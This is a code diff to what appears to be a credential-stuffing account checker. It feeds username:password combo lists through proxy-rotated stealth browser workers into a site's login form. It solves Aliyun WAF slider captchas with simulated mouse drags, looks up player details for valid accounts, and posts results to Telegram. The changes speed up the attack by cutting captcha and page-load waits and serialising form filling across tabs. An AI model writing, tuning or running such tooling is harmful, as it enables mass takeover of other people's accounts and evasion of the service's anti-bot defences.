@@ -1550,7 +1550,7 @@ def _induk_lookup_cfg() -> tuple[str, str]:
     return res
 
 
-async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "", wid: int = 0, vpn_coord=None):
+async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "", wid: int = 0, vpn_coord=None, record_stall: bool = True):
     global _lookup_exec
     induk_url, ag_tok = _induk_lookup_cfg()
     if not guid_int or not sess:
@@ -1565,7 +1565,8 @@ async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "",
                 ),
                 timeout=36.0,
             )
-            _PERF.record_stall('lookup', time.monotonic() - _tlk)
+            if record_stall:
+                _PERF.record_stall('lookup', time.monotonic() - _tlk)
             if sc == 200 and isinstance(rdata, dict) and isinstance(rdata.get('info_res'), dict):
                 return rdata['info_res']
             if sc != 200:
@@ -1574,7 +1575,8 @@ async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "",
         except asyncio.CancelledError:
             raise
         except Exception as ie:
-            _PERF.record_stall('lookup', time.monotonic() - _tlk)
+            if record_stall:
+                _PERF.record_stall('lookup', time.monotonic() - _tlk)
             _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Server info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
             dbg(f"w{wid} server lookup err ({guid_int}): {ie}")
         # Never fall back to client TCP socket when Induk server lookup is active (prevents host IP leak)
@@ -1617,7 +1619,8 @@ async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "",
                 loop.run_in_executor(_lookup_exec, get_player_info, guid_int, sess, dm, 5),
                 timeout=28.0,
             )
-        _PERF.record_stall('lookup', time.monotonic() - _tlk)
+        if record_stall:
+            _PERF.record_stall('lookup', time.monotonic() - _tlk)
     except Exception as ie:
         _lookup_timed_out = True
         _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
@@ -1726,7 +1729,7 @@ async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0, 
             sess = dec_d.get('session', '')
             guid_int = int(guid) if str(guid).isdigit() else 0
             try:
-                info_res = await _lookup_valid_info_async(dm, guid_int, sess, f"{u}:{pw}", wid=wid, vpn_coord=vpn_coord)
+                info_res = await _lookup_valid_info_async(dm, guid_int, sess, f"{u}:{pw}", wid=wid, vpn_coord=vpn_coord, record_stall=False)
             except asyncio.CancelledError:
                 raise
             except Exception as ex:
@@ -1890,9 +1893,7 @@ async def send_tg(text: str):
         def _post_tg():
             with urllib.request.urlopen(req, timeout=8) as r:
                 r.read()
-        _t0 = time.monotonic()
         await loop.run_in_executor(None, _post_tg)
-        _PERF.record_stall('lookup', time.monotonic() - _t0)
     except Exception:
         pass
 
@@ -2937,8 +2938,8 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             return 1.04 if cur_m < 1.0 else 0.96
 
         if _USING_PATCHRIGHT:
-            # Aliyun Captcha needs a brief beat after DOM mount for pointer/sensor init.
-            await asyncio.sleep(0.35)
+            # Aliyun Captcha needs a brief beat after DOM mount for pointer/sensor init (~0.22-0.32s Bezier follows).
+            await asyncio.sleep(0.15)
         mult = 1.0
         for _try_idx in range(3):
             if _try_idx > 0:
@@ -2971,7 +2972,7 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                                 break
                         if refreshed_box:
                             if _USING_PATCHRIGHT:
-                                await asyncio.sleep(0.35)
+                                await asyncio.sleep(0.15)
                             box = refreshed_box
                         elif cur_box:
                             box = cur_box
@@ -3038,7 +3039,7 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             _poll_end = time.monotonic() + (13.0 if _USING_PATCHRIGHT else 5.0)
             while time.monotonic() < _poll_end:
                 try:
-                    await asyncio.wait_for(verdict_evt.wait(), timeout=0.25)
+                    await asyncio.wait_for(verdict_evt.wait(), timeout=(0.04 if t001_seen else 0.20))
                 except asyncio.TimeoutError:
                     pass
                 vcode = verdict_q[-1] if verdict_q else ''
@@ -4817,7 +4818,8 @@ async def _page_has_block_dom(page) -> bool:
 
 
 async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, waf_lock: asyncio.Lock | None = None,
-                               drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> tuple[str, dict]:
+                               drag_lock: asyncio.Lock | None = None, bring_front: bool = False,
+                               fill_lock: asyncio.Lock | None = None) -> tuple[str, dict]:
     """Submit form and capture login response using Direct Vue Bridge + Fallback Natural Typing."""
     api_result = {"json": None, "raw": None, "had_waf": False, "waf_html": False, "waf_blocked": False, "proxy_err": False, "proxy_407": False, "proxy_err_detail": ""}
     resp_event = asyncio.Event()
@@ -5118,10 +5120,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                         nonlocal email_input, pwd_input, _skip_initial_submit
                         if (not getattr(page, '_obv_warmed', False)) and hasattr(page, 'wait_for_load_state'):
                             with contextlib.suppress(Exception):
-                                await page.wait_for_load_state('load', timeout=8000)
-                            with contextlib.suppress(Exception):
-                                await page.wait_for_load_state('networkidle', timeout=2500)
-                        _flk = _get_win_fill_lock() if _PLAT.get('is_win') else contextlib.nullcontext()
+                                await page.wait_for_load_state('load', timeout=2500)
+                        _flk = fill_lock if fill_lock is not None else (_get_win_fill_lock() if _PLAT.get('is_win') else contextlib.nullcontext())
                         async with _flk:
                             for _ftry in range(3):
                                 inputs_cur = await page.query_selector_all('input')
@@ -5177,6 +5177,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                                         raise
                             else:
                                 await page.keyboard.press('Enter')
+                        with contextlib.suppress(Exception):
+                            page._obv_warmed = True
                         return 'SUBMITTED'
                     _pr_sub = await _pr_fill_and_submit()
                     if _pr_sub == 'CLIENT_INVALID_FMT':
@@ -5214,12 +5216,29 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     if btn: await btn.click()
                     else: await page.keyboard.press('Enter')
 
-        # 3. Fast client-validation + early slider check (avoid 8.5s blind sleep if frontend slider popped before POST)
-        if not _skip_initial_submit and not req_sent.is_set() and not resp_event.is_set():
+        async def _wait_req_or_early_slider(max_s: float = 1.5):
+            if req_sent.is_set() or resp_event.is_set():
+                return
             try:
-                await asyncio.wait_for(req_sent.wait(), timeout=1.5)
+                await asyncio.wait_for(req_sent.wait(), timeout=min(0.18, max_s))
+                return
             except asyncio.TimeoutError:
                 pass
+            if req_sent.is_set() or resp_event.is_set():
+                return
+            try:
+                _st_q = await page.evaluate(_SLIDER_STATE_JS)
+                if _st_q and _st_q.get('vis'):
+                    return
+            except Exception:
+                pass
+            if max_s > 0.18 and not resp_event.is_set():
+                with contextlib.suppress(asyncio.TimeoutError):
+                    await asyncio.wait_for(req_sent.wait(), timeout=max_s - 0.18)
+
+        # 3. Fast client-validation + early slider check (avoid 1.5s blind sleep if frontend slider popped before POST)
+        if not _skip_initial_submit:
+            await _wait_req_or_early_slider(1.5)
         _early_slider = bool(_skip_initial_submit)
         if not _early_slider and not req_sent.is_set() and not resp_event.is_set() and not api_result["json"] and not api_result["had_waf"] and not api_result["proxy_err"]:
             try:
@@ -5317,7 +5336,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     return _proxy_err_res()
                 if api_result["json"] or api_result["had_waf"]:
                     break
-                await _wait_req_or_resp(req_sent, resp_event, timeout_s=3.0)
+                await _wait_req_or_resp(req_sent, resp_event, timeout_s=(3.0 if api_result["waf_html"] else 1.0))
                 if api_result["proxy_407"] and not api_result["json"]:
                     return 'ERR', {'message': '407_TRAFFIC_EXHAUSTED', 'proxy_407': True}
                 if api_result["proxy_err"] and not api_result["had_waf"] and not api_result["json"]:
@@ -5351,22 +5370,21 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                                 }
                             }""")
                             btn = await page.query_selector('.content-but')
-                            if btn:
-                                try:
-                                    await btn.click(timeout=3000)
+                            _rflk = fill_lock if fill_lock is not None else (_get_win_fill_lock() if _PLAT.get('is_win') else contextlib.nullcontext())
+                            async with _rflk:
+                                if btn:
+                                    try:
+                                        await btn.click(timeout=3000)
+                                        did_resubmit = True
+                                    except Exception:
+                                        did_resubmit = False
+                                else:
+                                    await page.keyboard.press('Enter')
                                     did_resubmit = True
-                                except Exception:
-                                    did_resubmit = False
-                            else:
-                                await page.keyboard.press('Enter')
-                                did_resubmit = True
                         if not did_resubmit:
                             return 'WAF', {'message': 'waf_challenge_unsolved'}
                         did_resubmit_ok = True
-                        try:
-                            await asyncio.wait_for(req_sent.wait(), timeout=1.5)
-                        except asyncio.TimeoutError:
-                            pass
+                        await _wait_req_or_early_slider(1.5)
                         if not req_sent.is_set() and not resp_event.is_set() and not api_result["json"] and not api_result["had_waf"] and not api_result["proxy_err"]:
                             try:
                                 if _USING_PATCHRIGHT and not vue_submitted and not await _inputs_match():
@@ -7988,9 +8006,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             raise RuntimeError("ufasproxy lease expired/closed - stopping worker")
                         _use_lk_t, _use_bf_t = _needs_browser_drag_lock(shared_browser, n_tabs)
                         _mlk = _get_browser_mouse_lock(cur_browser) if _use_lk_t else None
+                        _wflk = _mlk if _mlk is not None else contextlib.nullcontext()
                         kind, res_data = await do_login_via_browser(
                             p_tab, ctx, u, pw, wid, waf_lock=(waf_lock if _use_lk_t else None),
-                            drag_lock=_mlk, bring_front=_use_bf_t,
+                            drag_lock=_mlk, bring_front=_use_bf_t, fill_lock=_wflk,
                         )
                     except Exception as ex:
                         kind, res_data = 'ERR', {'message': str(ex)[:60]}
